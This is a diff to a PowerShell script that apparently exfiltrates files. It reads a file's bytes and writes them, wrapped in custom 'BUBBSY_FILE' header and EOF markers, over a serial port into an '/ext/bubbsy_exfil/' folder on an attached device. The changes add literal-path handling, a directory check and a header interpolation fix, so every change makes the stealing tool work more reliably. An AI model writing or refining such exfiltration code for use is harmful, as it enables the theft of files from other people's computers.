@@ -81,19 +81,23 @@ try {
         Write-Host "[+] Stream transmitted successfully!" -ForegroundColor Green
     }
     elseif ($PSCmdlet.ParameterSetName -eq "File") {
-        if (-not (Test-Path $FilePath)) {
-            Write-Error "[-] File not found: $FilePath"
+        if (-not (Test-Path -LiteralPath $FilePath -PathType Leaf)) {
+            if (Test-Path -LiteralPath $FilePath -PathType Container) {
+                Write-Error "[-] '$FilePath' is a directory. Please specify a file path (e.g. -FilePath 'C:\test.txt')."
+            } else {
+                Write-Error "[-] File not found: $FilePath"
+            }
             exit 1
         }
 
-        $item = Get-Item $FilePath
+        $item = Get-Item -LiteralPath $FilePath
         $fileName = $item.Name
         $fileBytes = [System.IO.File]::ReadAllBytes($item.FullName)
         $fileSize = $fileBytes.Length
 
         Write-Host "[*] Sending '$fileName' ($fileSize bytes) to /ext/bubbsy_exfil/$fileName..." -ForegroundColor Cyan
 
-        $hdr = [System.Text.Encoding]::UTF8.GetBytes(">>>BUBBSY_FILE:$fileName:$fileSize<<<`n")
+        $hdr = [System.Text.Encoding]::UTF8.GetBytes(">>>BUBBSY_FILE:${fileName}:${fileSize}<<<`n")
         $ftr = [System.Text.Encoding]::UTF8.GetBytes("`n>>>BUBBSY_EOF<<<`n")
 
         $port.Write($hdr, 0, $hdr.Length)
